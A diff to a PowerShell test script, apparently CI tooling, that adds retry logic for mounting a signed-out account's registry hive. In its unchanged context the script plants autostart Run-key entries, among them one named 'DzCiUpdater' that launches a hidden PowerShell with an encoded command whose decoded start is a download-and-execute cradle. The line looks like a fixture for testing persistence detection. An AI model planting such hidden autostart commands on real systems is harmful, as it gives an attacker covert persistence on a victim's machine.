@@ -65,8 +65,18 @@ try {
   $hive = Join-Path $prof 'NTUSER.DAT'
   # Native tools write to stderr; under 'Stop' 5.1 would end a retry loop.
   $ErrorActionPreference = 'Continue'
-  & reg.exe load ("HKU\" + $plant) $hive 2>&1 | Out-Null
-  if ($LASTEXITCODE -ne 0) { throw "could not mount the throwaway account's registry to plant in it" }
+  # The profile leaves HKU before the profile service lets go of the file, so
+  # the mount is retried like the unmount below (2026-12-10: one run failed
+  # here with the message thrown away). Its own words and the attempt count
+  # are printed, so a failure names its cause and a slow release is measured.
+  $loaded = $false; $loadOut = ''; $tries = 0
+  for ($i = 1; $i -le 15 -and -not $loaded; $i++) {
+    $tries = $i
+    $loadOut = ((& reg.exe load ("HKU\" + $plant) $hive 2>&1) | Out-String).Trim()
+    if ($LASTEXITCODE -eq 0) { $loaded = $true } else { Start-Sleep -Seconds 1 }
+  }
+  if (-not $loaded) { throw ("could not mount the throwaway account's registry to plant in it, after $tries attempts: " + $loadOut) }
+  Write-Host ("MEASURED: the signed-out account's registry mounted on attempt {0}" -f $tries)
   try {
     & reg.exe add ("HKU\$plant\Software\Microsoft\Windows\CurrentVersion\Run") /v 'DzCiUpdater' /t REG_SZ /d 'powershell.exe -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA' /f | Out-Null
     & reg.exe add ("HKU\$plant\Software\Microsoft\Windows\CurrentVersion\Run") /v 'DzCiOneDrive' /t REG_SZ /d '"C:\Program Files\Microsoft OneDrive\OneDrive.exe" /background' /f | Out-Null
